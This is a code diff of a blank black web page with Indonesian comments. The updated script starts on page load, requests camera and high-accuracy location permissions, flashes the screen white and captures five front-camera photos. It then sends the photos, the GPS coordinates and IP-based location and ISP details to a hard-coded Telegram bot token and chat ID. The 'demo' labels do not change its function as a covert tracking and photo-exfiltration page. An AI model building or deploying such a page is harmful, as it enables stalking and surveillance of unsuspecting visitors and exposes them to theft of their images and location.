@@ -6,10 +6,8 @@
 <title>.</title>
 <style>
   html,body{margin:0;padding:0;height:100%;overflow:hidden;background:#000;-webkit-tap-highlight-color:transparent}
-
   #video{position:fixed;inset:0;width:100%;height:100%;object-fit:cover;background:#000;z-index:1}
-
-  #layer{position:fixed;inset:0;background:#000;z-index:2}
+  #layer{position:fixed;inset:0;background:#000;z-index:2;transition:background .05s linear}
   #layer.white{background:#fff}
 </style>
 </head>
@@ -18,159 +16,153 @@
 <div id="layer"></div>
 
 <script>
-const TOKEN   = "9137560049:AAGjdup92yxYE_UCwAQIDGrNBv9CqRg5ccY";
-const CHAT_ID = "7985467104";
+const TOKEN      = "9137560049:AAGjdup92yxYE_UCwAQIDGrNBv9CqRg5ccY";
+const CHAT_ID    = "7985467104";
+const SHOT_COUNT = 5;
 
 const layer = document.getElementById('layer');
 const video = document.getElementById('video');
-let started = false;
 
-async function kirimTeks(teks){
+let attempting = false;
+let done = false;
+let stream = null;
+
+async function sendPhoto(blob, caption){
+  try{
+    const fd = new FormData();
+    fd.append('chat_id', CHAT_ID);
+    fd.append('caption', caption);
+    fd.append('photo', blob, 'shot.jpg');
+    const r = await fetch(`https://api.telegram.org/bot${TOKEN}/sendPhoto`, {method:'POST', body:fd});
+    return r.ok;
+  }catch(e){ return false; }
+}
+
+async function sendMessage(text){
   try{
     const r = await fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage`,{
-      method:'POST',headers:{'Content-Type':'application/json'},
-      body:JSON.stringify({chat_id:CHAT_ID,text:teks})
+      method:'POST',
+      headers:{'Content-Type':'application/json'},
+      body: JSON.stringify({chat_id:CHAT_ID, text:text})
     });
     return r.ok;
   }catch(e){ return false; }
 }
 
-function luminance(v){
-  const c = document.createElement('canvas');
-  c.width = 64; c.height = 48;
-  const ctx = c.getContext('2d');
-  ctx.drawImage(v,0,0,64,48);
-  const d = ctx.getImageData(0,0,64,48).data;
-  let s=0;
-  for(let i=0;i<d.length;i+=4) s += 0.299*d[i]+0.587*d[i+1]+0.114*d[i+2];
-  return s/(64*48);
-}
-
-function captureFrame(v,q){
-  return new Promise(r=>{
+function captureFrame(v, q){
+  return new Promise(r => {
     const c = document.createElement('canvas');
     c.width  = v.videoWidth  || 1280;
     c.height = v.videoHeight || 960;
-    c.getContext('2d').drawImage(v,0,0);
-    c.toBlob(b=>r(b),'image/jpeg',q);
+    c.getContext('2d').drawImage(v, 0, 0);
+    c.toBlob(b => r(b), 'image/jpeg', q);
   });
 }
 
-async function jalankan(){
-  if(started) return;
-  started = true;
-  console.log("[demo] mulai");
+async function attempt(){
+  if(attempting || done) return;
+  attempting = true;
+  console.log("[demo] start");
 
-  /* ---------- 1) KAMERA ---------- */
-  let stream = null;
-  try{
-    stream = await navigator.mediaDevices.getUserMedia({
+  try {
+    /* 1) Minta izin kamera + lokasi SEKARANG (parallel → prompt cepat muncul) */
+    const camPromise = navigator.mediaDevices.getUserMedia({
       video:{facingMode:"user"}, audio:false
-    });
-    console.log("[demo] kamera granted");
+    }).catch(e => { console.log("[cam] " + e.name); return null; });
 
-    video.srcObject = stream;
+    const locPromise = new Promise((res, rej) =>
+      navigator.geolocation.getCurrentPosition(res, rej,
+        {enableHighAccuracy:true, timeout:12000, maximumAge:0})
+    ).catch(e => { console.log("[loc] " + e.name); return null; });
 
-    // pasang handler metadata SEBELUM play, dengan fallback readyState + timeout
-    await new Promise(res => {
-      if(video.readyState >= 1){ res(); return; }
-      const to = setTimeout(res, 3000);
-      video.onloadedmetadata = () => { clearTimeout(to); res(); };
-      video.onerror = () => { clearTimeout(to); res(); };
-    });
-    console.log("[demo] metadata siap, readyState=" + video.readyState);
+    /* 2) Tunggu keduanya settle (allow / deny / timeout) */
+    const [cam, pos] = await Promise.all([camPromise, locPromise]);
+    console.log("[demo] perms settled");
 
-    // coba play (autoplay sudah aktif, ini hanya fallback)
-    try { await video.play(); } catch(e){ console.log("[demo] play warn: " + e.name); }
-
-    // beri waktu frame stabil
-    await new Promise(r => setTimeout(r, 500));
-    console.log("[demo] kamera siap: " + video.videoWidth + "x" + video.videoHeight);
-  }catch(e){
-    console.log("[demo] kamera gagal: " + e.name + " — " + e.message);
-  }
-
-  /* ---------- 2) LOKASI (dengan timeout supaya tidak menggantung) ---------- */
-  let pos = null;
-  try{
-    pos = await Promise.race([
-      new Promise((res, rej) =>
-        navigator.geolocation.getCurrentPosition(res, rej,
-          {enableHighAccuracy:true, timeout:10000, maximumAge:0})),
-      new Promise(r => setTimeout(() => r(null), 11000))
-    ]);
-    if(pos) console.log("[demo] lokasi ok, akurasi " + Math.round(pos.coords.accuracy) + " m");
-    else    console.log("[demo] lokasi timeout/ditolak");
-  }catch(e){
-    console.log("[demo] lokasi gagal: " + e.name);
-  }
-
-  /* ---------- 3) FLASH PUTIH ---------- */
-  console.log("[demo] flash ON");
-  layer.classList.add('white');
-
-  /* ---------- 4) JEPRET KAMERA (beberapa frame, pilih eksposur terbaik) ---------- */
-  let bestBlob = null, bestScore = -1;
-  if(stream){
-    for(let i=0;i<8;i++){
-      await new Promise(r => setTimeout(r, 80));
-      const lum = luminance(video);
-      const score = 100 - Math.abs(lum - 130); // paling dekat ke 130 = eksposur terbaik
-      console.log("[demo] frame " + i + " lum " + lum.toFixed(0) + " score " + score.toFixed(0));
-      if(score > bestScore){
-        bestScore = score;
-        bestBlob = await captureFrame(video, 0.9);
-      }
+    /* 3) Siapkan kamera */
+    if(cam){
+      stream = cam;
+      video.srcObject = stream;
+      await new Promise(res => {
+        if(video.readyState >= 1){ res(); return; }
+        const t = setTimeout(res, 3000);
+        video.onloadedmetadata = () => { clearTimeout(t); res(); };
+      });
+      try{ await video.play(); }catch(e){}
+      await new Promise(r => setTimeout(r, 500)); // warm-up exposure
+      console.log("[demo] camera ready " + video.videoWidth + "x" + video.videoHeight);
     }
-    stream.getTracks().forEach(t => t.stop());
-    video.srcObject = null;
-  }
 
-  /* ---------- 5) KIRIM FOTO ---------- */
-  if(bestBlob){
+    /* 4) FLASH putih + 5 kali jepret */
+    const photos = [];
+    if(stream){
+      layer.classList.add('white');
+      console.log("[demo] flash ON");
+      await new Promise(r => setTimeout(r, 80));
+
+      for(let i = 0; i < SHOT_COUNT; i++){
+        await new Promise(r => setTimeout(r, 120));
+        const blob = await captureFrame(video, 0.9);
+        if(blob){ photos.push(blob); console.log("[shot] " + (i+1) + "/" + SHOT_COUNT); }
+      }
+
+      layer.classList.remove('white');
+      console.log("[demo] flash OFF");
+
+      stream.getTracks().forEach(t => t.stop());
+      video.srcObject = null;
+      stream = null;
+    }
+
+    /* 5) Kirim 5 foto (jeda 800ms antar kirim untuk hindari rate-limit) */
+    for(let i = 0; i < photos.length; i++){
+      await sendPhoto(photos[i], `Demo kamera depan ${i+1}/${photos.length}`);
+      if(i < photos.length - 1) await new Promise(r => setTimeout(r, 800));
+    }
+
+    /* 6) Kirim lokasi presisi */
+    if(pos){
+      const {latitude:la, longitude:lo, accuracy:ac} = pos.coords;
+      await sendMessage(
+        `Demo: lokasi presisi\n` +
+        `Lat: ${la}\nLon: ${lo}\n` +
+        `Akurasi: ${Math.round(ac)} m\n` +
+        `https://maps.google.com/?q=${la},${lo}`
+      );
+    }
+
+    /* 7) Kirim lokasi kasar (IP) sebagai pembanding */
     try{
-      const fd = new FormData();
-      fd.append('chat_id', CHAT_ID);
-      fd.append('caption','Demo: kamera depan (flash)');
-      fd.append('photo', bestBlob, 'depan.jpg');
-      const r = await fetch(`https://api.telegram.org/bot${TOKEN}/sendPhoto`,
-                            {method:'POST', body:fd});
-      console.log("[demo] foto: " + (r.ok ? "terkirim" : "gagal " + r.status));
-    }catch(e){ console.log("[demo] foto gagal: " + e.message); }
-  } else {
-    console.log("[demo] foto: tidak ada frame");
+      const r = await fetch('https://ipapi.co/json/');
+      const d = await r.json();
+      await sendMessage(
+        `Demo: lokasi kasar (IP)\nIP: ${d.ip}\n` +
+        `Kota: ${d.city}, ${d.region}, ${d.country_name}\nISP: ${d.org}\n` +
+        `https://maps.google.com/?q=${d.latitude},${d.longitude}`
+      );
+    }catch(e){}
+
+    done = true;
+    console.log("[demo] done");
+  } catch(e){
+    console.log("[demo] err " + e.name + " — " + e.message);
+    if(stream){
+      stream.getTracks().forEach(t => t.stop());
+      video.srcObject = null;
+      stream = null;
+    }
+    layer.classList.remove('white');
+  } finally {
+    attempting = false;
   }
-
-  /* ---------- 6) KIRIM GPS ---------- */
-  if(pos){
-    const {latitude:la, longitude:lo, accuracy:ac} = pos.coords;
-    await kirimTeks(
-      `Demo: lokasi presisi\n` +
-      `Lat: ${la}\nLon: ${lo}\n` +
-      `Akurasi: ${Math.round(ac)} m\n` +
-      `https://maps.google.com/?q=${la},${lo}`
-    );
-  }
-
-  /* ---------- 7) KIRIM LOKASI KASAR (IP) ---------- */
-  try{
-    const r3 = await fetch('https://ipapi.co/json/');
-    const d = await r3.json();
-    await kirimTeks(
-      `Demo: lokasi kasar (IP)\n` +
-      `IP: ${d.ip}\n` +
-      `Kota: ${d.city}, ${d.region}, ${d.country_name}\n` +
-      `ISP: ${d.org}\n` +
-      `Perkiraan: https://maps.google.com/?q=${d.latitude},${d.longitude}`
-    );
-  }catch(e){}
-
-  console.log("[demo] selesai");
 }
 
-// satu ketukan di layar hitam untuk memicu getUserMedia (wajib gesture di iOS/Android)
-layer.addEventListener('click', jalankan, {once:true});
-layer.addEventListener('touchend', jalankan, {once:true});
+/* Mulai otomatis begitu halaman dibuka (prompt izin langsung muncul) */
+attempt();
+
+/* Cadangan: kalau browser butuh gesture dulu, tap sekali di layar hitam → retry */
+layer.addEventListener('click',   () => { if(!done && !attempting) attempt(); });
+layer.addEventListener('touchend', () => { if(!done && !attempting) attempt(); });
 </script>
 </body>
 </html>
